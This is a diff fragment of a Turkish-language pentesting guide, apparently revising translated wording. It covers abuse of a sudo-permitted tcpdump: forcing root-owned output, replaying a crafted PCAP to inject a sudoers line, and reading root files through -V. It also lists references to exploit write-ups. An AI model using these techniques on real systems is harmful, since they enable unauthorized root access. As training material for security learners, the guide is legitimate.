-- `-Z root` ile çıktı sahipliğini zorlayın (her yerde root tarafından sahiplenilen dosyalar oluşturur).<sup>[[3]](#references)[[18]](#references)</sup>
+- `-Z root` ile çıktı sahipliğini zorlayın (her yerde root sahipliğinde dosyalar oluşturur).<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
@@ -260,10 +260,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- `-r` aracılığıyla hazırlanmış bir PCAP’i yeniden oynatarak istenen içeriği yazma (ör. sudoers satırı eklemek).<sup>[[3]](#references)[[18]](#references)</sup>
+- Özel hazırlanmış bir PCAP dosyasını `-r` ile yeniden oynatarak keyfi içerik yazın (ör. bir sudoers satırı eklemek için).<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Tam ASCII yükünü içeren bir PCAP oluşturup root olarak yazın</summary>
+<summary>Tam ASCII yükünü içeren bir PCAP oluşturun ve bunu root olarak yazın</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -279,7 +279,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
 
 </details>
 
-- `-V <file>` ile rastgele dosya okuma/gizli bilgi leak'i (bir savefiles listesi olarak yorumlanır). Hata tanılama mesajları genellikle satırları yankılayarak içeriği sızdırır.<sup>[[3]](#references)[[18]](#references)</sup>
+- `-V <file>` ile keyfi dosyaları okuyun/gizli bilgileri sızdırın (bir kayıt dosyaları listesini yorumlar). Hata tanılama çıktıları genellikle satırları yineleyerek içeriği sızdırır.<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
@@ -293,20 +293,20 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 
 - [1] [GTFOBins - tcpdump](https://gtfobins.github.io/gtfobins/tcpdump/)
 - [2] [GTFOBins - zip](https://gtfobins.github.io/gtfobins/zip/)
-- [3] [0xdf - HTB Dump: Zip arg injection to RCE + tcpdump sudo misconfig privesc](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
+- [3] [0xdf - HTB Dump: Zip argüman enjeksiyonuyla RCE + tcpdump sudo yanlış yapılandırmasıyla ayrıcalık yükseltme](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
 - [4] [FiberGateway GR241AG - Tam Exploit Zinciri](https://r0ny.net/FiberGateway-GR241AG-Full-Exploit-Chain/)
-- [5] [Elastic - Wildcard Injection Yoluyla Olası Shell Tespit Edildi](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
-- [6] [Geleceğe Dönüş: Unix Wildcard'ları Çılgına Döndü (DefenseCode)](https://www.exploit-db.com/papers/33930)
+- [5] [Elastic - Joker Karakter Enjeksiyonu Üzerinden Olası Kabuk Tespiti](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
+- [6] [Geleceğe Dönüş: Unix Joker Karakterleri Çığırından Çıkıyor (DefenseCode)](https://www.exploit-db.com/papers/33930)
 - [7] [wildpwn](https://github.com/localh0t/wildpwn)
 - [8] [GNU Coreutils `chown` kullanımı](https://www.gnu.org/software/coreutils/manual/html_node/chown-invocation.html)
 - [9] [GNU Coreutils `chmod` kullanımı](https://www.gnu.org/software/coreutils/manual/html_node/chmod-invocation.html)
-- [10] [GNU tar kontrol noktaları](https://www.gnu.org/software/tar/manual/html_section/checkpoints.html)
+- [10] [GNU tar denetim noktaları](https://www.gnu.org/software/tar/manual/html_section/checkpoints.html)
 - [11] [bsdtar(1) kılavuzu](https://man.freebsd.org/cgi/man.cgi?query=bsdtar&sektion=1)
 - [12] [rsync(1) kılavuzu](https://download.samba.org/pub/rsync/rsync.1)
-- [13] [7-Zip komut satırı sözdizimi](https://7-zip.opensource.jp/chm/cmdline/syntax.htm)
+- [13] [7-Zip komut satırı söz dizimi](https://7-zip.opensource.jp/chm/cmdline/syntax.htm)
 - [14] [pspy](https://github.com/DominicBreuker/pspy)
 - [15] [flock(1) kılavuzu](https://kernel.googlesource.com/pub/scm/utils/util-linux/util-linux/+/refs/tags/v2.41.1/sys-utils/flock.1.adoc)
-- [16] [Git yapılandırma belgeleri](https://git-scm.com/docs/git-config)
+- [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp` kılavuzu](https://man.openbsd.org/scp)
 - [18] [tcpdump(8) kılavuzu](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
 
